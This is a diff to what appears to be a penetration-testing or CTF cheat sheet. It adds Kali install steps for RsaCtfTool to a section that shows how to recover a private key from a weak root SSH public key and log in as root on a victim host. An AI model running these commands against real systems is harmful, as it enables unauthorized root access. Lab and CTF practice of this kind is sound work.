@@ -19,7 +19,15 @@
 
 ## Crack weak public key
 * https://github.com/lethanhtung01011980/RsaCtfTool
-* `git clone https://github.com/Ganapati/RsaCtfTool`
+
+To install in Kali
+* `git clone https://github.com/Ganapati/RsaCtfTool.git`
+* `cd RsaCtfTool`
+* `sudo apt-get install libgmp3-dev libmpc-dev`
+* `python3 -m venv .`
+* `. bin/activate`
+* `pip install -r "requirements.txt"`
+
 * `RsaCtfTool.py --publickey ./rootauthorizedsshkey.pub --private > root.key`
 * `ssh root@victim-ip -i root.key`
 
